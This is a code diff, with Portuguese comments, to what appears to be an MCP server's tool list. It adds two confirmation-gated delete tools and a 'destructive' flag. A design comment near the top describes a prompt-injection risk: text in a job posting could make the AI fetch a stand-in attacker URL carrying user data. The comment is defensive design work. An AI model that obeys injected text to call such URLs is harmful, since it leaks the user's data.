@@ -68,6 +68,8 @@ export interface Tool<S extends z.ZodObject = z.ZodObject> {
   description: string;
   schema: S;
   readOnly: boolean;
+  /** Apaga dados: o cliente de IA deve pedir confirmação. */
+  destructive?: boolean;
   /**
    * O servidor abre um endereço escolhido pelo modelo. Mesmo sem gravar nada, é um canal de vazamento: um texto de vaga
    * pode mandar a IA "ler" https://atacante/?dados=... Por isso pede a confirmação da pessoa, como uma escrita.
@@ -293,6 +295,28 @@ export const TOOLS = [
         frequencyHours: args.frequenciaHoras,
         enabled: args.ativa,
       }),
+  }),
+  // Exclusões: as únicas do MCP. Não são somente leitura, então needsConfirmation() exige a confirmação
+  // da pessoa antes de cada uma. O servidor só apaga itens da própria conta (outro usuário recebe 404).
+  tool({
+    name: "jobdragon_fonte_excluir",
+    title: "Excluir fonte de concursos ou hackathons",
+    description:
+      "Exclui uma fonte cadastrada pela pessoa. Não apaga concursos nem vagas já encontrados. Precisa da confirmação da pessoa antes de rodar.",
+    schema: z.object({ fonteId: id }),
+    readOnly: false,
+    destructive: true,
+    run: (client, args) => client.request("DELETE", apiPath(["contest-sources", args.fonteId])),
+  }),
+  tool({
+    name: "jobdragon_concurso_excluir",
+    title: "Excluir concurso ou programa da conta",
+    description:
+      "Exclui da conta um concurso, hackathon, bootcamp ou programa cadastrado. Não se inscreve e não mexe na página oficial. Precisa da confirmação da pessoa antes de rodar.",
+    schema: z.object({ concursoId: id }),
+    readOnly: false,
+    destructive: true,
+    run: (client, args) => client.request("DELETE", apiPath(["contests", args.concursoId])),
   }),
   tool({
     name: "jobdragon_vaga_ocultar",
